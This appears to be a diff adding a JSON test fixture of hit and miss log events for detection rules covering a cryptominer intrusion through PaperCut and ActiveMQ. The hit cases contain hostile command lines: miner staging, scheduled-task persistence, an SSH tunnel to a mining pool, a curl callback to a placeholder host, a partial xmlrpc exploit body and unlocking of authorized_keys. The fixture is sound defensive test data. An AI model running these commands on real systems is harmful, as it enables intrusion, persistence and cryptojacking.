@@ -1,0 +1,430 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "PaperCut route",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "sh",
+      "process.executable": "/usr/bin/sh",
+      "process.command_line": "sh -c chmod +x /tmp/.vsync-pc-1198/p2s_kdev.bin w.sh",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "srv1",
+      "file.path": "/tmp/.vsync-pc-1198/p2s_kdev.bin"
+     }
+    ]
+   },
+   {
+    "name": "ActiveMQ route",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "tar",
+      "process.executable": "/usr/bin/tar",
+      "process.command_line": "tar xzf /var/lib/.sysd-a1b2c3d4/m.tgz",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "srv1",
+      "file.path": "/var/lib/.sysd-a1b2c3d4/m.tgz"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "systemd and cache files",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "systemd",
+      "process.executable": "/usr/bin/systemd",
+      "process.command_line": "/usr/lib/systemd/systemd --user",
+      "process.parent.name": "systemd",
+      "process.parent.executable": "/usr/bin/systemd"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "srv1",
+      "file.path": "/var/lib/systemd/timers/stamp-apt"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "srv1",
+      "file.path": "/tmp/.X11-unix/X0"
+     }
+    ]
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "task and log",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "win1",
+      "user.name": "SYSTEM",
+      "process.name": "schtasks",
+      "process.executable": "C:\\Windows\\System32\\schtasks",
+      "process.command_line": "schtasks /create /tn EdgeUpdSvcpc-1198 /sc minute /mo 7 /tr C:\\Windows\\Temp\\x.bat",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Program Files\\PaperCut MF\\server\\bin\\win\\cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "win1",
+      "file.path": "C:\\Windows\\Temp\\msedge_upd.log"
+     }
+    ]
+   },
+   {
+    "name": "SYSTEM task and tunnel",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "win1",
+      "user.name": "SYSTEM",
+      "process.name": "schtasks",
+      "process.executable": "C:\\Windows\\System32\\schtasks",
+      "process.command_line": "schtasks /create /tn WinCacheSync /ru SYSTEM /sc minute /mo 5",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Program Files\\PaperCut MF\\server\\bin\\win\\cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "win1",
+      "user.name": "SYSTEM",
+      "process.name": "ssh.exe",
+      "process.executable": "C:\\Windows\\System32\\ssh.exe",
+      "process.command_line": "C:\\Windows\\System32\\OpenSSH\\ssh.exe -i C:\\Windows\\Temp\\k -o StrictHostKeyChecking=no -N -L 8899:pool.supportxmr.example.test:443",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Program Files\\PaperCut MF\\server\\bin\\win\\cmd.exe"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "Edge updater and cache files",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "win1",
+      "user.name": "SYSTEM",
+      "process.name": "schtasks",
+      "process.executable": "C:\\Windows\\System32\\schtasks",
+      "process.command_line": "schtasks /run /tn MicrosoftEdgeUpdateTaskMachineCore",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Program Files\\PaperCut MF\\server\\bin\\win\\cmd.exe"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "win1",
+      "file.path": "C:\\ProgramData\\Microsoft\\Windows\\Caches\\cversions.2.db"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "PaperCut on Linux",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "papercut",
+      "host.os.type": "linux",
+      "process.name": "sh",
+      "process.executable": "/usr/bin/sh",
+      "process.command_line": "/bin/sh -c setsid nohup /bin/sh /tmp/spc-1198.sh pc-1198 &",
+      "process.parent.name": "java",
+      "process.parent.executable": "/usr/bin/java"
+     }
+    ]
+   },
+   {
+    "name": "ActiveMQ callback",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "activemq",
+      "host.os.type": "linux",
+      "process.name": "bash",
+      "process.executable": "/usr/bin/bash",
+      "process.command_line": "bash -c curl -s http://files.example.test/amq-hit-$(hostname)-$(id -u)",
+      "process.parent.name": "java",
+      "process.parent.executable": "/usr/bin/java"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "Java starts normal tools",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "papercut",
+      "host.os.type": "linux",
+      "process.name": "sh",
+      "process.executable": "/usr/bin/sh",
+      "process.command_line": "/bin/sh -c df -k",
+      "process.parent.name": "java",
+      "process.parent.executable": "/usr/bin/java"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "activemq",
+      "host.os.type": "linux",
+      "process.name": "curl",
+      "process.executable": "/usr/bin/curl",
+      "process.command_line": "curl -s http://mq.example.test/health",
+      "process.parent.name": "java",
+      "process.parent.executable": "/usr/bin/java"
+     }
+    ]
+   },
+   {
+    "name": "same script started by an administrator",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "admin",
+      "host.os.type": "linux",
+      "process.name": "sh",
+      "process.executable": "/usr/bin/sh",
+      "process.command_line": "/bin/sh -c setsid nohup /bin/sh /opt/app/start.sh &",
+      "process.parent.name": "bash",
+      "process.parent.executable": "/usr/bin/bash"
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "exploit request",
+    "events": [
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.5",
+      "destination.ip": "198.51.100.9",
+      "url.path": "/rpc/providers/xmlrpc",
+      "http.request.method": "POST",
+      "user_agent.original": "Python-xmlrpc/3.10",
+      "http.request.body.content": "<methodCall>print-provider.registerPrinter4 function convert(tag) { new java.lang.ProcessBuilder(cmd) }"
+     }
+    ]
+   },
+   {
+    "name": "server fetches the miner",
+    "events": [
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.5",
+      "destination.ip": "198.51.100.9",
+      "url.path": "/kdevcfg-pc-1198.json",
+      "http.request.method": "GET",
+      "user_agent.original": "Wget/1.21"
+     },
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.5",
+      "destination.ip": "198.51.100.9",
+      "url.path": "/kdev.bin",
+      "http.request.method": "GET",
+      "user_agent.original": "Wget/1.21"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal print provider and download",
+    "events": [
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.5",
+      "destination.ip": "198.51.100.9",
+      "url.path": "/rpc/providers/xmlrpc",
+      "http.request.method": "POST",
+      "user_agent.original": "PaperCut Print Provider",
+      "http.request.body.content": "<methodCall>print-provider.registerPrinter4 Office-2"
+     },
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.5",
+      "destination.ip": "198.51.100.9",
+      "url.path": "/api/jolokia/read",
+      "http.request.method": "GET",
+      "url.query": "ignoreErrors=true"
+     },
+     {
+      "_index": "logs-network_traffic.http-*",
+      "source.ip": "10.0.0.5",
+      "destination.ip": "198.51.100.9",
+      "url.path": "/files/setup.bat",
+      "http.request.method": "GET"
+     }
+    ]
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "firewall chain",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "iptables",
+      "process.executable": "/usr/bin/iptables",
+      "process.command_line": "iptables -N APIBLOCK",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     }
+    ]
+   },
+   {
+    "name": "key unlocked and SSH settings removed",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "chattr",
+      "process.executable": "/usr/bin/chattr",
+      "process.command_line": "chattr -i /root/.ssh/authorized_keys",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "rm",
+      "process.executable": "/usr/bin/rm",
+      "process.command_line": "rm -f /etc/ssh/sshd_config.d/50-cloud-init.conf",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "administrator lifts a ban",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "fail2ban-client",
+      "process.executable": "/usr/bin/fail2ban-client",
+      "process.command_line": "fail2ban-client set sshd unbanip 198.51.100.4",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "iptables",
+      "process.executable": "/usr/bin/iptables",
+      "process.command_line": "iptables -L -n",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     }
+    ]
+   },
+   {
+    "name": "one SSH change only",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv2",
+      "user.name": "root",
+      "host.os.type": "linux",
+      "process.name": "rm",
+      "process.executable": "/usr/bin/rm",
+      "process.command_line": "rm -f /etc/ssh/sshd_config.d/old.conf",
+      "process.parent.name": "sh",
+      "process.parent.executable": "/usr/bin/sh"
+     }
+    ],
+    "esql_only": true
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "pool lookup and miner hash",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "srv1",
+      "process.name": "p2s_kdev.bin",
+      "dns.question.name": "@refang:pool.supportxmr[.]com"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "process.hash.sha256": "b20f39fc00d242e706b6c30367ad811c676e0575050a4ec2f30104b696944b49",
+      "destination.ip": "@refang:164.52.193[.]95"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "other traffic",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "srv1",
+      "dns.question.name": "updates.example.test",
+      "destination.ip": "198.51.100.9"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "srv1",
+      "process.hash.sha256": "0000000000000000000000000000000000000000000000000000000000000000"
+     }
+    ]
+   }
+  ]
+ }
+}
